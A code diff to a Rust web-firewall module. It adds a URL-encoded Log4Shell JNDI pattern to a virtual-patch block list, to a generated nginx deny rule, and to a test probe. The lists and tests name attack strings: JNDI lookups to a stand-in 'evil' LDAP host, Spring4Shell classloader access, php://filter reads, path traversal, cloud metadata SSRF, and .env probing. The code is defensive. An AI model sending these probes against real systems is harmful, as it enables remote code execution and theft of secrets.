@@ -350,8 +350,9 @@ pub fn evaluate_waf(
     }
     // Virtual patches for high-signal exploit patterns (Log4Shell,
     // Spring4Shell, PHP filter chains, cloud metadata SSRF, secrets probing).
-    const VIRTUAL_PATCH: [&str; 7] = [
+    const VIRTUAL_PATCH: [&str; 8] = [
         "${jndi:",
+        "%24%7bjndi:",
         "class.module.classloader",
         "php://filter",
         "php://input",
@@ -819,7 +820,7 @@ fn render_protection(out: &mut String, waf: &Waf, headers: &SecHeaders) {
         out.push_str("    server_tokens off;\n");
         out.push_str("    if ($request_uri ~* \"(\\.\\./|\\.%2e|%2e%2e|/etc/passwd|/proc/self)\") { return 403; }\n");
         out.push_str("    if ($query_string ~* \"(union[\\+]?select|sleep\\(|benchmark\\(|<script|javascript:|into[\\+]?outfile)\") { return 403; }\n");
-        out.push_str("    if ($request_uri ~* \"(\\$\\{jndi:|class\\.module\\.classloader|php://filter|php://input|169\\.254\\.169\\.254|/\\.git/config|/\\.env)\") { return 403; }\n");
+        out.push_str("    if ($request_uri ~* \"(\\$\\{jndi:|%24%7bjndi:|class\\.module\\.classloader|php://filter|php://input|169\\.254\\.169\\.254|/\\.git/config|/\\.env)\") { return 403; }\n");
         if waf.level == "strict" {
             out.push_str("    if ($request_method !~ ^(GET|HEAD|POST|PUT|PATCH|DELETE|OPTIONS)$) { return 405; }\n");
         }
@@ -1081,6 +1082,7 @@ mod tests {
         }
         for probe in [
             "/?x=${jndi:ldap://evil/a}",
+            "/?x=%24%7Bjndi:ldap://evil/a}",
             "/?class.module.classLoader=foo",
             "/?q=php://filter/convert.base64-encode/resource=index",
             "/.env",
